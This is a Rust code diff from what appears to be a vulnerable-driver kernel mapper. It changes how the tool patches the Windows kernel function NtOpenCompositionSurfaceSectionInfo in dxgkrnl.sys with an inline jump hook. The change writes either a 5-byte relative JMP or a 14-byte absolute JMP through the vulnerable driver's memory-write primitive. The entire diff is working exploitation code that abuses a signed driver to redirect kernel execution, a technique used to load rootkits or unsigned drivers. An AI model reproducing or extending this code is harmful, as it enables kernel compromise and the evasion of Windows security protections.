@@ -16,22 +16,36 @@ impl<'a, T: DriverMap> VulnDriverMap<'a, T> {
             }
             victim_func = hook.victim_func;
             original_bytes = hook.original_bytes;
-        }  else {
+        } else {
             let exported = self.get_func_addr("dxgkrnl.sys", r"C:\Windows\System32\drivers\dxgkrnl.sys", "NtOpenCompositionSurfaceSectionInfo")?;
-            let mut orig = vec![0u8; 5];
+            let mut orig = vec![0u8; 14];
             self.vuln_read_memory(exported, &mut orig)?;
             victim_func = exported;
             original_bytes = orig;
         }
+
         let next_insn = victim_func.as_u64() + 5;
         let rel = (target.as_u64() as i64) - (next_insn as i64);
-        let rel_32 = i32::try_from(rel).map_err(|_| MapErr::AddressTooFar)?;
-        let rel_bytes = rel_32.to_le_bytes();
-        let mut new_bytes = [0u8; 5];
-        new_bytes[0] = 0xE9;
-        new_bytes[1..5].copy_from_slice(&rel_bytes);
-        self.vuln_write_memory(victim_func, &new_bytes)?;
-        self.func_hook = Some(FuncHook {victim_func, original_bytes, hook_mod});
+        if let Ok(rel_32) = i32::try_from(rel) {
+            let rel_bytes = rel_32.to_le_bytes();
+            let mut new_bytes = [0u8; 5];
+            new_bytes[0] = 0xE9;
+            new_bytes[1..5].copy_from_slice(&rel_bytes);
+            self.vuln_write_memory(victim_func, &new_bytes)?;
+        } else {
+            let mut new_bytes = [0u8; 14];
+            new_bytes[0] = 0xFF;
+            new_bytes[1] = 0x25;
+            new_bytes[2] = 0x00;
+            new_bytes[3] = 0x00;
+            new_bytes[4] = 0x00;
+            new_bytes[5] = 0x00;
+            let target_bytes = target.as_u64().to_le_bytes();
+            new_bytes[6..14].copy_from_slice(&target_bytes);
+            self.vuln_write_memory(victim_func, &new_bytes)?;
+        }
+
+        self.func_hook = Some(FuncHook { victim_func, original_bytes, hook_mod });
         Ok(())
     }
 
